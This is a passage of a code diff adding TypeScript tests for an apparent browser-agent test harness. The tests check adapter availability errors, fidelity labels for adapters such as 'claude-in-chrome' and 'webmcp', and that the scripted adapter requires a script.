+      await expect(adapter.start(journey, ctx)).rejects.toBeInstanceOf(AdapterNotAvailableError);
+    }
+    expect(createAdapter('claude-in-chrome').fidelity).toBe('real_product');
+    expect(createAdapter('webmcp').fidelity).toBe('generic');
+  });
+
+  test('the scripted adapter needs a script', async () => {
+    const page = await newPage();
+    const [journey] = demo('none');
+    const ctx: AdapterContext = {
+      page,
+      journey,
+      agent: { harness: 'scripted' },
+      model: null,
+      runDir: '',
+      allowLocalhost: true,
+    };
+    await expect(createAdapter('scripted').start(journey, ctx)).rejects.toThrow(/needs a script/);
+  });
+});
